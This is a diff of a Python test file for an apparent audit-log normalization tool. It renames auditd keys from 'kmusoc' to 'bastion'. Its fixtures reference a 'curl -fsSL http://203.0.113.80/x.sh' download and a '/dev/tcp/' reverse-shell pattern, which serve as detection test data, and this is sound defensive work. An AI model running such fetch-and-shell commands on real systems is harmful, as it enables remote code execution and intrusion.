@@ -99,10 +99,10 @@ def test_field_mapping_from_fixtures(db_session: Session, tenants: TwoTenants) -
     curl = execs["curl -fsSL http://203.0.113.80/x.sh"]
     assert curl.actor_user == "alice" and curl.actor_uid == 1001
     assert curl.actor_process == "/usr/bin/curl" and len(curl.raw_refs) == 3
-    assert curl.details["audit_key"] == "kmusoc_exec"
+    assert curl.details["audit_key"] == "bastion_exec"
     assert any("/dev/tcp/" in c for c in execs if c)
     watched = {e.details["audit_key"]: e for e in by_type["file_access"]}
-    assert watched["kmusoc_sudoers"].target_file.startswith("/etc/sudoers")
+    assert watched["bastion_sudoers"].target_file.startswith("/etc/sudoers")
 
 
 def test_renormalizing_is_idempotent(db_session: Session, tenants: TwoTenants) -> None:
@@ -132,7 +132,7 @@ def test_auditd_record_arriving_late_updates_the_event(
     syscall = _line(
         "audisp-syslog",
         "type=SYSCALL msg=audit(1795950000.000:77): arch=c000003e syscall=59 success=yes "
-        'auid=1001 uid=0 comm="sh" exe="/usr/bin/dash" key="kmusoc_exec" SYSCALL=execve '
+        'auid=1001 uid=0 comm="sh" exe="/usr/bin/dash" key="bastion_exec" SYSCALL=execve '
         'AUID="alice"',
     )
     execve = _line(
